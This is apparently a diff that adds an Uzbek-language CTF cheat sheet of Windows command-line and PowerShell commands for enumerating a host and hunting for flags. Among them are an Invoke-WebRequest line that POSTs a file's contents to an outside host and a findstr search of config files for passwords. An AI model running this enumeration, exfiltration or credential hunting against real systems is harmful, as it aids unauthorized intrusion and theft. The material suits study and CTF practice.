@@ -1,0 +1,66 @@
+Buyruq CTFda vazifasi Misol
+whoami Qaysi foydalanuvchi ekanligingiz whoami /priv – imtiyozlarni ko‘rish
+hostname Mashina nomi Keyin boshqa mashinaga ulanishda kerak
+systeminfo OS versiyasi, patchlar systeminfo | findstr /i "hotfix"
+ipconfig IP manzil, tarmoq interfeyslari ipconfig /all – DNS, DHCP
+net user Tizimdagi foydalanuvchilar net user Administrator – detal
+net localgroup Guruh a’zolari net localgroup Administrators
+tasklist Qaysi jarayonlar ishlamoqda tasklist /v | findstr "cmd"
+wmic Kuchli tizim boshqaruvi wmic process get name,processid                     
+
+
+Buyruq CTFda vazifasi Misol
+dir Fayl va papkalarni ko‘rish dir /s *flag* – rekursiv qidiruv
+cd Papka o‘zgartirish cd C:\Users\Public
+type Fayl mazmunini o‘qish type flag.txt
+findstr Matn ichidan qidirish findstr /s /i "CTF{" *.txt
+where Fayl joylashuvini topish where /r C:\ flag.txt
+tree Papka tuzilmasini ko‘rish tree C:\Users /F 
+
+
+cd C:\ & dir /s /b *.txt | findstr /i flag
+
+Buyruq CTFda vazifasi Misol
+set Barcha o‘zgaruvchilar set | findstr flag
+echo %VAR% Aniq o‘zgaruvchini ko‘rish echo %USERPROFILE%
+path Qidiruv yo‘llari path – qayerdan exe ishlashini bilish
+
+Buyruq CTFda vazifasi Misol
+netstat Qaysi portlar ochiq netstat -ano – PID bilan
+ping Tarmoq ulanishi ping 10.10.10.1
+nslookup DNS so‘rov nslookup ctf.com
+arp -a Tarmoqdagi qo‘shnilar arp -a – boshqa IP larni topish
+
+
+Buyruq CTFda vazifasi Misol
+dir /r Alternativ ma'lumot oqimlari dir /r – :flag ko‘rinadi
+more < file:stream ADS ni o‘qish more < flag.txt:secret
+type con > file Fayl yaratish (agar echo ishlamasa) type con > temp.txt (Ctrl+Z tugatadi)
+
+
+Buyruq CTFda vazifasi Misol
+Get-ChildItem Fayl qidirish gci -recurse -filter *flag*
+Select-String Matn qidirish sls -path "*.txt" -pattern "CTF"
+Get-Content Fayl o‘qish gc flag.txt
+Get-Process Jarayonlar gps | where {$_.ProcessName -like "*cmd*"}
+Invoke-WebRequest HTTP so‘rov (flag yuborish) iwr -uri http://10.10.10.10:8000 -method POST -body (gc flag.txt)
+
+
+# Eng tez flag qidiruv
+cd C:\ & findstr /s /i /m "CTF{" *.*
+
+# Barcha txt fayllarni o‘qish
+for /r C:\ %i in (*.txt) do @echo %i && type "%i"
+
+# Yashirin fayllarni ko‘rish (jumladan ADS)
+dir /s /r * | findstr /i ":$DATA"
+
+# Environment variable ichida flag
+set | findstr /i "ctf"
+
+# Qaysi jarayonlar internetga ulangan
+netstat -ano | findstr ESTABLISHED
+
+# Foydalanuvchi paroli yoki kalit (credential) qidirish
+findstr /s /i "password" *.config *.ini *.xml
+
